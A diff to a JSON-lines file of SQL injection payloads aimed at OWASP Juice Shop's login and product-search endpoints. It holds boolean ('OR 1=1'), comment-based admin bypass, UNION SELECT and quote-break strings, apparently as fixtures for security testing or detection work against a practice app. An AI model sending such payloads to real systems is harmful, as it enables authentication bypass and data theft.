@@ -9,3 +9,5 @@
 {"path": "/rest/user/login", "method": "POST", "location": "body-json", "param": "email", "raw": "' OR '1'='1'-- ", "decoded": "' OR '1'='1'-- ", "family": "boolean", "extra": {"password": "x"}}
 {"path": "/rest/user/login", "method": "POST", "location": "body-json", "param": "email", "raw": "admin@juice-sh.op'-- ", "decoded": "admin@juice-sh.op'-- ", "family": "boolean", "extra": {"password": "x"}}
 {"path": "/rest/user/login", "method": "POST", "location": "body-json", "param": "email", "raw": "' UNION SELECT 1,2,3,4,5,6,7-- ", "decoded": "' UNION SELECT 1,2,3,4,5,6,7-- ", "family": "union", "extra": {"password": "x"}}
+{"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "apple'))-- ", "decoded": "apple'))-- ", "family": "quote_break"}
+{"path": "/rest/user/login", "method": "POST", "location": "body-json", "param": "email", "raw": "admin@juice-sh.op'-- quote", "decoded": "admin@juice-sh.op'-- quote", "family": "quote_break", "extra": {"password": "x"}}
